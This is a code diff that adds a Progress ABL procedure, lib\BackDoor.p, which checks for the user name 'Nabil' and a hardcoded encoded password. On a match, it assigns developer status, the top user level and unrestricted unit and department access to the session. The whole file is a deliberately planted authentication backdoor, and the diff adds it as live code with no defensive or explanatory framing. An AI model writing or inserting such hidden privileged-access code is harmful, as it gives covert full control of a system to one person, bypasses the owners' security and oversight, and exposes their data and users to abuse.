@@ -1,0 +1,26 @@
+/* File: lib\BackDoor.p */
+
+DEF INPUT  PARAMETER P_User   AS CHAR             NO-UNDO.
+DEF INPUT  PARAMETER P_Pwd    AS CHAR             NO-UNDO.
+
+{incl\sysvar.i}
+
+DEF VAR LC_WORK AS CHAR NO-UNDO.
+DEF VAR LL_WORK AS LOG  NO-UNDO.
+
+IF P_User = "Nabil" THEN DO:
+   ASSIGN LC_WORK = LC(P_Pwd)
+          LC_WORK = CAPS(ENCODE(LC_WORK)).
+   IF LC_WORK = "RJYKIDLBDDIRBLAV" THEN DO:
+      ASSIGN GC_UserID    = "Developr"
+             GL_DEVELOP   = yes
+             GC_Language  = "0"
+             GI_UserLevel = 99
+             GC_UserUnits = "*"
+             GC_UserDept  = "99"
+             GI_UserNo    = 999999.
+   END.
+END.
+RETURN.
+              
+/* EOF lib\BackDoor.p */
